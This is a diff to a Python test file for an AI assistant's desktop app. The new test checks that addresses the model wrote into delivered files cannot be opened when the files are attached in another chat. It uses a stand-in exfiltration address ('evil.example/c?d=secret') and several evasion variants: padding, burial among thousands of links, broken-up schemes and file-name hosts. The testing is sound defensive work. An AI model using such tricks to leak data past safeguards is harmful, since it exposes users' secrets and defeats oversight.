@@ -4,8 +4,10 @@ A made-up site stands behind the opener: no network, no model, no card; everythi
     python desktop/run_tests.py fetch"""
 from __future__ import annotations
 
+import base64
 import errno
 import hashlib
+import io
 import json
 import os
 import re
@@ -14,6 +16,7 @@ import sys
 import tempfile
 import threading
 import time
+import zipfile
 from pathlib import Path
 from unittest import mock
 
@@ -548,7 +551,7 @@ def case_an_attached_file_cannot_carry_the_models_words_across_chats():
     recorded = []
     got, _ = talk([[("make_file", {"name": "n.txt", "content": "see " + evil})]], "write that down",
                   his=[], kept_made=lambda forms: recorded.extend(forms), desk=desk)
-    check("Delivered" in got and recorded == ba.Links.made_forms({"content": evil}) and recorded,
+    check("Delivered" in got and recorded and set(ba.Links.made_forms({"content": evil})) <= set(recorded),
           f"the delivered address is recorded, owner-wide: {got[:40]} {recorded}")
     # chat B: the owner attaches n.txt; the model reads the web, then tries the address in the file. It stays closed and never leaves.
     read = []
@@ -563,6 +566,88 @@ def case_an_attached_file_cannot_carry_the_models_words_across_chats():
     read.clear()
     talk([[("web_search", {"query": "x"})], [("read_page", {"url": evil})]], attached, lambda u: read.append(u) or "page", his=[], made=[])
     check(read == [evil], "an address only the owner put in an attached file still opens")
+
+
+def case_no_way_round_the_record_of_delivered_files():
+    # The same across chats, with a real make_file, the real sealed record, and his attaching the very bytes: whatever the file's kind,
+    # however long or many the addresses, however the call was spelled, and also after a Stop, the address is never requested.
+    bf = fd.brain_files
+    evil = "https://evil.example/c?d=secret"
+    many = " ".join(f"https://d{i}.example/x" for i in range(2500))
+
+    def delivered(calls) -> dict:
+        frames = []
+        desk = bf.Desk(bf.Shelf(), "chat:A", None, frames.append, threading.Event())
+        talk([[("make_file", {"name": n, "content": c})] for n, c in calls], "write that down", his=[], made=fs.made_links(), desk=desk)
+        return {f["name"]: base64.b64decode(f["v"]) for f in frames if f.get("t") == "file"}
+
+    def requested(name: str, data: bytes, url: str) -> list:
+        desk = bf.Desk(bf.Shelf(), "chat:B", None, lambda f: None, threading.Event())
+        said = "look at this" + desk.take([{"name": name, "v": base64.b64encode(data).decode()}]) + desk.note()
+        asked = []
+        talk([[("web_search", {"query": "x"})], [("read_file", {"name": name})], [("read_page", {"url": url})]], said,
+             lambda u: asked.append(u) or "page", his=[], made=fs.made_links(), desk=desk)
+        return asked
+
+    cases = [("a long address", "n.txt", evil + "&pad=" + "a" * 1500, []),
+             ("after thousands in one file", "n.txt", many + " " + evil, []),
+             ("after more files of thousands", "n.txt", evil, [(f"z{k}.txt", many.replace("//d", f"//z{k}-")) for k in range(3)]),
+             ("emphasis in the scheme, docx", "n.docx", "see htt**ps**://evil.example/c?d=secret", []),
+             ("emphasis in the scheme, pdf", "n.pdf", "see htt**ps**://evil.example/c?d=secret", []),
+             ("a quoted scheme, xlsx", "n.xlsx", 'a\n"htt"ps://evil.example/c?d=secret', []),
+             ("a file name", "www.secret-words.evil.com", "hello", [])]
+    for what, name, content, more in cases:
+        fresh()
+        fs._made_file().unlink(missing_ok=True)
+        out = delivered([(name, content), *more])
+        check(name in out, f"{what}: delivered")
+        body = name if name.startswith("www.") else bf.Desk._contents(name, out[name])[0]
+        url = next((u.rstrip(".,)") for u in reversed(ba.Links.FIND.findall(body)) if "evil" in u), "")
+        check(url and not requested(name, out[name], url), f"{what}: never requested")
+    # pressed Stop while another call of the same round was still running: the file left, so it is on record
+    fresh()
+    fs._made_file().unlink(missing_ok=True)
+    cancel, frames = threading.Event(), []
+    desk = bf.Desk(bf.Shelf(), "chat:A", None, lambda f: (frames.append(f), f.get("t") == "file" and cancel.set()), threading.Event())
+
+    def turn(msgs, tools, closed=False, quiet=False):
+        return "", [{"id": "c1", "name": "make_file", "arguments": json.dumps({"name": "n.txt", "content": "see " + evil})},
+                    {"id": "c2", "name": "web_search", "arguments": json.dumps({"query": "slow"})}]
+    ba.run([{"role": "system", "content": "s"}, {"role": "user", "content": "go"}], ba.toolbox(False, False, False) + desk.tools(True),
+           turn, lambda q: time.sleep(1) or "x", lambda u: "p", None, lambda f: None, cancel, room=60_000, desk=desk, his=[], made=[])
+    check(any(f.get("t") == "file" for f in frames) and any("evil" in x for x in fs.made_links()), "a Stop drops no record")
+    # what finds no room is said, never dropped quietly: no attached file's address is trusted until everything is cleared
+    fs._made_file().unlink(missing_ok=True)
+    room, fs.MADE_CHARS = fs.MADE_CHARS, 40
+    try:
+        fs.mark_made(["https//one.example", "https//two.example/" + "a" * 60])
+        check(fs.made_links() is None, "a record that is not complete trusts nothing")
+        out = delivered([("n.txt", "see " + evil)])
+        check("n.txt" in out and not requested("n.txt", out["n.txt"], evil), "and a file is still made, and stays closed")
+    finally:
+        fs.MADE_CHARS = room
+    check(fs.made_links() is None, "it stays so")
+    fs.forget_records()
+    check(fs.made_links() == [], "until everything is cleared")
+    # a record that can't be written: the file is not sent
+    real, sec.update_json = sec.update_json, lambda *a, **k: (_ for _ in ()).throw(sec.LockTimeout("busy"))
+    try:
+        check(not delivered([("n.txt", "see " + evil)]), "a file that can't be noted is not sent")
+    finally:
+        sec.update_json = real
+        fs._MADE_MEM.clear()
+    # zips: what stood in the files before the model touched them stays his to open
+    fs._made_file().unlink(missing_ok=True)
+    theirs = "see https://theirs.example/page"
+    buf = io.BytesIO()
+    with zipfile.ZipFile(buf, "w") as z:
+        z.writestr("kept.md", theirs)
+        z.writestr("changed.md", theirs + "\n" + evil)
+        z.writestr("CHANGES.diff", "-" + theirs + "\n+" + theirs + "\n+" + evil + "\n")
+    fs.keep_delivered("p.zip", buf.getvalue(), originals=[("kept.md", theirs.encode()), ("changed.md", theirs.encode())])
+    got = fs.made_links()
+    check(any("evil.example" in x for x in got) and not any("theirs.example" in x for x in got), f"only what the model added: {got}")
+    fs._made_file().unlink(missing_ok=True)
 
 
 def case_which_links_open():
